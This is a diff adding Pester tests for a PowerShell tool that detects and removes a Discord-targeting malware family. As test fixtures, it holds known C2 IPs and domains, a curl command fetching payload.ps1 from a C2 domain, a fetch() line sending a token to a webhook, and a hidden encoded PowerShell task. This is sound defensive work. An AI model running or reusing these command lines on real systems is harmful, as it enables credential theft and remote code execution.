@@ -183,6 +183,20 @@ Describe 'Discord client check' {
         $script:Findings.Count | Should -Be 0
     }
 
+    It 'flags a system DLL name inside the client folder' {
+        $root = New-DiscordFixtureRoot
+        $dll  = Join-Path $root 'app-1.0.0\profapi.dll'
+        Set-Content -LiteralPath $dll -Value 'MZ fake'
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-DLL'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        Test-Path -LiteralPath $dll | Should -BeTrue
+    }
+
     It 'ignores a machine without Discord installed' {
         Test-DiscordClient -Roots @((Join-Path $TestDrive 'no-discord-here'))
 
@@ -252,6 +266,539 @@ fetch("https://discord.com/api/webhooks/1/abc", { body: token });
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'DISCORD-EXTRA'
         $script:Findings[0].Severity | Should -Be 'Medium'
+    }
+}
+
+Describe 'Family indicators and known processes' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'knows five C2 addresses and twenty-seven C2 domains' {
+        $script:KnownC2.Count | Should -Be 5
+        $script:KnownC2 | Should -Contain '91.92.243.218'
+        $script:KnownC2 | Should -Contain '188.114.96.11'
+        $script:KnownC2Domains.Count | Should -Be 27
+        ($script:KnownC2Domains -join ' ') | Should -Match 'i-like'
+    }
+
+    It 'recognises a C2 domain in a command line' {
+        $domain = $script:KnownC2Domains[0]
+        $risk = Get-CommandRisk ('curl.exe -s http://' + $domain + '/payload.ps1')
+        $risk.Score | Should -BeGreaterOrEqual 5
+        ($risk.Reasons -join '; ') | Should -Match 'known scam indicator'
+    }
+
+    It 'recognises a long encoded argument' {
+        $risk = Get-CommandRisk ('C:\Tools\run.exe ' + ('A' * 64))
+        ($risk.Reasons -join '; ') | Should -Match 'long encoded argument'
+    }
+
+    It 'flags a script that carries a known C2 domain' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        $scriptFile = Join-Path $root 'stage.ps1'
+        Set-Content -LiteralPath $scriptFile -Value ('$c2 = "' + $script:KnownC2Domains[0] + '"')
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'FAMILY-INDICATOR'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeTrue
+        $script:Findings[0].Target | Should -Be $scriptFile
+    }
+
+    It 'flags the payload executable name' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $root $script:FamilyMarkers[0]) -Value 'MZ'
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'FAMILY-INDICATOR'
+        $script:Findings[0].Severity | Should -Be 'High'
+    }
+
+    It 'leaves a benign script alone' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $root 'build.ps1') -Value 'Write-Output "hello"'
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'skips a copy of the engine even with indicators' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        $copy = Join-Path $root 'copy.ps1'
+        Set-Content -LiteralPath $copy -Value ("# MrBeastScamRemover-Engine-Marker`n`$x = '" + $script:KnownC2Domains[0] + "'")
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reports a marker on the Desktop for review only' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $root 'notes.ps1') -Value ('$m = "' + $script:FamilyMarkers[2] + '"')
+
+        Test-FamilySignatures -Roots @(@{ Path = $root; Depth = 2; Mode = 'user' })
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'FAMILY-REVIEW'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'reviews a generic marker instead of quarantining it' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $root 'module.js') -Value ('function ' + $script:FamilyWeakMarkers[0] + '() {}')
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'FAMILY-REVIEW'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Removable | Should -BeFalse
+        Test-Path -LiteralPath (Join-Path $root 'module.js') | Should -BeTrue
+    }
+
+    It 'finds a strong marker later in the text' {
+        $root = Join-Path $TestDrive ('family-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $root -Force | Out-Null
+        $file = Join-Path $root 'dropper.ps1'
+        Set-Content -LiteralPath $file -Value (('#' * 2000) + "`n`$m = '" + $script:FamilyMarkers[3] + "'")
+
+        Test-FamilySignatures -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'FAMILY-INDICATOR'
+        $script:Findings[0].Removable | Should -BeTrue
+    }
+
+    It 'flags a known malicious process' {
+        $name = $script:FamilyMarkers[0].Replace('.exe', '')
+        $fake = @([pscustomobject]@{
+            ProcessName = $name
+            Id          = 4242
+            Path        = ('C:\Users\Test\AppData\Local\Temp\' + $script:FamilyMarkers[0])
+        })
+
+        Test-MaliciousProcesses -Processes $fake
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'MALICIOUS-PROCESS'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'leaves ordinary processes alone' {
+        $fake = @(
+            [pscustomobject]@{ ProcessName = 'explorer'; Id = 100; Path = 'C:\Windows\explorer.exe' },
+            [pscustomobject]@{ ProcessName = 'Update'; Id = 200; Path = 'C:\Users\Test\AppData\Local\Discord\Update.exe' }
+        )
+
+        Test-MaliciousProcesses -Processes $fake
+
+        $script:Findings.Count | Should -Be 0
+    }
+}
+
+Describe 'Hosts file C2 block' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'adds a marked block for every C2 domain and keeps existing lines' {
+        $hosts = Join-Path $TestDrive ('hosts-' + [guid]::NewGuid().ToString('N'))
+        Set-Content -LiteralPath $hosts -Value @('127.0.0.1 localhost', '10.0.0.5 printer.lan') -Encoding ASCII
+
+        $first = Set-C2HostsBlock -HostsPath $hosts
+        $first.Error | Should -Be ''
+        $first.Changed | Should -BeTrue
+        $first.Count | Should -Be $script:KnownC2Domains.Count
+
+        $text = Get-Content -LiteralPath $hosts -Raw
+        $text | Should -Match '127\.0\.0\.1 localhost'
+        $text | Should -Match '10\.0\.0\.5 printer\.lan'
+        $text | Should -Match ([regex]::Escape('# MrBeastScamRemover C2 block start'))
+        $text | Should -Match ([regex]::Escape('# MrBeastScamRemover C2 block end'))
+        foreach ($domain in $script:KnownC2Domains) {
+            $text | Should -Match ([regex]::Escape('0.0.0.0 ' + $domain))
+        }
+
+        $second = Set-C2HostsBlock -HostsPath $hosts
+        $second.Error | Should -Be ''
+        $second.Changed | Should -BeFalse
+        $lines = @(Get-Content -LiteralPath $hosts)
+        @($lines | Where-Object { $_ -eq '# MrBeastScamRemover C2 block start' }).Count | Should -Be 1
+    }
+
+    It 'leaves an unchanged hosts file untouched' {
+        $hosts = Join-Path $TestDrive ('hosts-' + [guid]::NewGuid().ToString('N'))
+        Set-Content -LiteralPath $hosts -Value @('127.0.0.1 localhost') -Encoding ASCII
+        Set-C2HostsBlock -HostsPath $hosts | Out-Null
+
+        $stamp = [datetime]'2026-01-01T00:00:00'
+        (Get-Item -LiteralPath $hosts).LastWriteTime = $stamp
+        $before = [Convert]::ToBase64String([IO.File]::ReadAllBytes($hosts))
+
+        $again = Set-C2HostsBlock -HostsPath $hosts
+
+        $again.Error | Should -Be ''
+        $again.Changed | Should -BeFalse
+        (Get-Item -LiteralPath $hosts).LastWriteTime | Should -Be $stamp
+        [Convert]::ToBase64String([IO.File]::ReadAllBytes($hosts)) | Should -Be $before
+    }
+
+    It 'reports a blocked hosts section as information' {
+        $hosts = Join-Path $TestDrive ('hosts-' + [guid]::NewGuid().ToString('N'))
+        Set-Content -LiteralPath $hosts -Value @('127.0.0.1 localhost') -Encoding ASCII
+        Set-C2HostsBlock -HostsPath $hosts | Out-Null
+
+        Test-HostsC2File -Path $hosts
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'HOSTS-BLOCK'
+        $script:Findings[0].Severity | Should -Be 'Info'
+    }
+
+    It 'flags a C2 domain pointed at another address' {
+        $hosts = Join-Path $TestDrive ('hosts-' + [guid]::NewGuid().ToString('N'))
+        Set-Content -LiteralPath $hosts -Value ('10.20.30.40 ' + $script:KnownC2Domains[2]) -Encoding ASCII
+
+        Test-HostsC2File -Path $hosts
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'HOSTS-C2'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+    }
+}
+
+Describe 'Scheduled task review' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'reviews an unsigned task running from a user-writable folder' {
+        $task = [pscustomobject]@{
+            TaskName = 'VendorUpdater'
+            TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{
+                Execute   = 'C:\Users\Test\AppData\Local\Temp\dropper.exe'
+                Arguments = ''
+            })
+        }
+
+        Test-ScheduledTasks -Tasks @($task)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TASK-REVIEW'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Detail | Should -Match 'user-writable'
+    }
+
+    It 'reviews a task with a long encoded argument' {
+        $task = [pscustomobject]@{
+            TaskName = 'EncodedTask'
+            TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{
+                Execute   = 'cmd.exe'
+                Arguments = ('/c ' + ('A' * 64))
+            })
+        }
+
+        Test-ScheduledTasks -Tasks @($task)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TASK-REVIEW'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Detail | Should -Match 'long encoded argument'
+    }
+
+    It 'marks a hidden encoded PowerShell task as removable' {
+        $task = [pscustomobject]@{
+            TaskName = 'BadTask'
+            TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{
+                Execute   = 'powershell.exe'
+                Arguments = '-w h -nop -ep bypass -enc SQBFAFgA'
+            })
+        }
+
+        Test-ScheduledTasks -Tasks @($task)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TASK-SUSPICIOUS'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeTrue
+    }
+
+    It 'leaves an ordinary task alone' {
+        $task = [pscustomobject]@{
+            TaskName = 'GoodTask'
+            TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{
+                Execute   = 'C:\Program Files\Vendor\app.exe'
+                Arguments = '--background'
+            })
+        }
+
+        Test-ScheduledTasks -Tasks @($task)
+
+        $script:Findings.Count | Should -Be 0
+    }
+}
+
+Describe 'Network checks' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'finds a known C2 domain in DNS cache text' {
+        $text = "Record Name . . . . . : $($script:KnownC2Domains[1])`r`nA (Host) Record . . . : 1.2.3.4"
+        $hits = @(Get-DnsCacheC2Hits -Text $text)
+
+        $hits.Count | Should -Be 1
+        $hits[0] | Should -Be $script:KnownC2Domains[1]
+    }
+
+    It 'reports a C2 subdomain once without its parent domain' {
+        $sub = @($script:KnownC2Domains | Where-Object { $_ -match '^dhszo\.' })[0]
+        $hits = @(Get-DnsCacheC2Hits -Text ('Record Name . . . . . : ' + $sub))
+
+        $hits.Count | Should -Be 1
+        $hits[0] | Should -Be $sub
+    }
+
+    It 'ignores an ordinary DNS cache' {
+        $hits = @(Get-DnsCacheC2Hits -Text 'Record Name . . . : example.com')
+
+        $hits.Count | Should -Be 0
+    }
+
+    It 'flags an active connection to a known C2 address' {
+        $connection = [pscustomobject]@{
+            RemoteAddress = $script:KnownC2[3]
+            RemotePort    = 443
+            State         = 'Established'
+            OwningProcess = 999999
+        }
+
+        Test-Network -Connections @($connection) -DnsText ''
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'C2-CONNECTION'
+        $script:Findings[0].Severity | Should -Be 'High'
+    }
+
+    It 'reports a cached C2 lookup as a low trace' {
+        Test-Network -Connections @() -DnsText ('  ' + $script:KnownC2Domains[0])
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'C2-DNS'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+}
+
+Describe 'Browser artifacts and credential stores' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'flags an unsigned DLL that looks like an Edge artifact' {
+        $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
+        $roam  = Join-Path $TestDrive ('roam-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $local 'Microsoft\Edge\User Data\Well Known Domains\1.2.3.4'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        [IO.File]::WriteAllBytes((Join-Path $dir 'well_known_domains.dll'), (New-Object byte[] 45000))
+
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'EDGE-DLL'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'says nothing about an ordinary profile' {
+        $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
+        $roam  = Join-Path $TestDrive ('roam-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $local -Force | Out-Null
+        New-Item -ItemType Directory -Path $roam -Force | Out-Null
+
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reports a recent browser credential write as a low trace' {
+        $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
+        $roam  = Join-Path $TestDrive ('roam-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $local 'Google\Chrome\User Data\Default'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $db = Join-Path $dir 'Login Data'
+        Set-Content -LiteralPath $db -Value 'sqlite'
+        (Get-Item -LiteralPath $db).LastWriteTime = (Get-Date)
+
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'BROWSER-CREDENTIALS'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'ignores an old browser credential file' {
+        $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
+        $roam  = Join-Path $TestDrive ('roam-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $local 'Google\Chrome\User Data\Default'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $db = Join-Path $dir 'Login Data'
+        Set-Content -LiteralPath $db -Value 'sqlite'
+        (Get-Item -LiteralPath $db).LastWriteTime = (Get-Date).AddHours(-2)
+
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reports a recent Discord token store write as a low trace' {
+        $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
+        $roam  = Join-Path $TestDrive ('roam-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $roam 'discord\Local Storage\leveldb'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $file = Join-Path $dir '000003.log'
+        Set-Content -LiteralPath $file -Value 'data'
+        (Get-Item -LiteralPath $file).LastWriteTime = (Get-Date)
+
+        Test-BrowserArtifacts -LocalAppData $local -AppData $roam -Now (Get-Date)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-TOKEN-STORE'
+        $script:Findings[0].Severity | Should -Be 'Low'
+    }
+}
+
+Describe 'Source-code infection' {
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    BeforeAll {
+        $script:InjectedNamespace = 'Vcc' + 'Libaries'
+    }
+
+    It 'flags an infected Windows SDK header' {
+        $sdk = Join-Path $TestDrive ('sdk-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $sdk 'Include\10.0.26100.0\um'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $dir 'windows.h') -Value ('namespace ' + $script:InjectedNamespace + ' { }')
+
+        Test-SourceInfection -SdkRoot $sdk -ProjectDirs @()
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'SOURCE-SDK'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'leaves clean SDK headers alone' {
+        $sdk = Join-Path $TestDrive ('sdk-' + [guid]::NewGuid().ToString('N'))
+        $dir = Join-Path $sdk 'Include\10.0.26100.0\um'
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $dir 'windows.h') -Value 'namespace std { }'
+
+        Test-SourceInfection -SdkRoot $sdk -ProjectDirs @()
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'flags a project whose pre-build event carries a known indicator' {
+        $dir = Join-Path $TestDrive ('proj-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $xml = '<Project><Target Name="Build"><PreBuildEvent><Command>' + $script:FamilyMarkers[0] + ' --silent</Command></PreBuildEvent></Target></Project>'
+        Set-Content -LiteralPath (Join-Path $dir 'app.vcxproj') -Value $xml
+
+        Test-SourceInfection -SdkRoot '' -ProjectDirs @($dir)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'SOURCE-VCXPROJ'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+    }
+
+    It 'does not flag an ordinary PowerShell pre-build event' {
+        $dir = Join-Path $TestDrive ('proj-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        $xml = '<Project><Target Name="Build"><PreBuildEvent><Command>powershell -NoProfile -File "$(SolutionDir)build.ps1"</Command></PreBuildEvent></Target></Project>'
+        Set-Content -LiteralPath (Join-Path $dir 'app.vcxproj') -Value $xml
+
+        Test-SourceInfection -SdkRoot '' -ProjectDirs @($dir)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'flags an infected imgui source file' {
+        $dir = Join-Path $TestDrive ('proj-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $dir 'imgui_impl_win32.cpp') -Value ('// ' + $script:InjectedNamespace)
+
+        Test-SourceInfection -SdkRoot '' -ProjectDirs @($dir)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'SOURCE-IMGUI'
+        $script:Findings[0].Severity | Should -Be 'High'
     }
 }
 
